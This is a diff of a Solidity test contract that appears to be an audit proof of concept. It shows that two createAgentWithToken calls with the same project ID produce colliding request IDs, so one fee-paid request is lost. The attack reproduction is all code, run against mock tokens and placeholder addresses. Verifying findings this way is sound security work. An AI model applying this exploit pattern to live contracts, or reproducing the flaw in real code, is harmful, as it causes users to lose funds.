@@ -1,37 +1,59 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_205_L00_r1 is ExhibitHarness {
+    address internal attacker = address(0xBEEF);
+    address internal feeWallet = address(0xFEE);
+    bytes32 internal constant PID = bytes32(uint256(0x1234));
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _attacker(attacker);
+        _protocol(address(blueprint));
 
-        bytes32 pid = keccak256("dup-project");
+        // Admin configures payment token and cost
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setFeeCollectionWalletAddress(feeWallet);
+
+        // Fund attacker and approve protocol
+        mockToken.mint(attacker, 1000e18);
+        vm.prank(attacker);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
         string memory prop = "base64Proposal";
-        string memory url1 = "https://server1.example";
-        string memory url2 = "https://server2.example";
+        string memory url1 = "https://a.example";
+        string memory url2 = "https://b.example";
 
-        // First request in this block
-        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(pid, prop, url1);
+        // First request
+        vm.prank(attacker);
+        bytes32 req1 = blueprint.createAgentWithToken(PID, prop, address(0), url1, address(mockToken));
 
-        // Second request in the SAME block, same projectId + same base64Proposal, different serverURL
-        bool ok2;
-        bytes32 req2;
-        try blueprint.createProjectIDAndDeploymentRequest(pid, prop, url2) returns (bytes32 r) {
-            ok2 = true;
-            req2 = r;
-        } catch {
-            ok2 = false;
-        }
+        // Second request: same projectId, same proposal, different serverURL
+        bytes memory data = abi.encodeWithSelector(
+            blueprint.createAgentWithToken.selector, PID, prop, address(0), url2, address(mockToken)
+        );
+        vm.prank(attacker);
+        (bool ok, bytes memory ret) = address(blueprint).call(data);
+        assertTrue(ok, "second createAgentWithToken reverted: projectId already exists");
 
-        // Claim requires the second call to succeed and overwrite the first request entry.
-        assertTrue(ok2, "second request reverted: hardcoded index overwrite not reproducible");
+        bytes32 req2 = abi.decode(ret, (bytes32));
 
-        // If both succeeded, the requestIDs must collide (index hardcoded to 0) and only one entry exists.
-        assertEq(req1, req2, "requestIDs should collide per claim");
+        // Claimed overwrite: request IDs collide because index is hardcoded to 0
+        assertEq(req1, req2, "requestIDs did not collide");
 
-        // Confirm the first request was overwritten: latest deployment request ID equals req2
-        bytes32 latest = blueprint.getLatestDeploymentRequestID(address(this));
-        assertEq(latest, req2, "latest deployment request should be the second one");
+        // Only one request can be finalized; the other is lost despite fees paid
+        vm.prank(workerAddress);
+        bool accepted = blueprint.submitDeploymentRequest(PID, req1);
+        assertTrue(accepted, "first request not accepted");
+
+        // Attempting to finalize the second (same) request must fail as it is already picked up
+        vm.prank(workerAddress);
+        (bool ok2,) = address(blueprint).call(
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, PID, req2)
+        );
+        assertFalse(ok2, "second request unexpectedly accepted");
     }
 }
